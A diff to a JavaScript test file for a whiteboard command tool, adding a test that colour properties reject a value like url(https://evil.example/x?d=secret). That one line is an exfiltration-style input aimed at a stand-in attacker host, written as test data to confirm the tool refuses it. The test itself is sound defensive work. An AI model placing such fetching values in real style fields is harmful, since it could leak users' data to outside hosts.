@@ -539,6 +539,14 @@ describe('element commands', () => {
     expect(board.children[0].text.children).toEqual([{ text: 'Bye', bold: true }]);
   });
 
+  it.each(['fill', 'stroke', 'textColor'])('refuses a %s that would fetch something', async (key) => {
+    const board = createTestBoard([shape('a')]);
+    const { exitCode, text } = await run(`patch a "${key}=url(https://evil.example/x?d=secret)"`, board);
+    expect(exitCode).toBe(1);
+    expect(text).toContain('is not a colour');
+    expect(board.children).toEqual([shape('a')]);
+  });
+
   it('fails without saving when no property could be patched', async () => {
     const onBoardPersist = vi.fn();
     const output = await run('patch a nope=1 bold', createTestBoard([shape('a')]), { onBoardPersist });
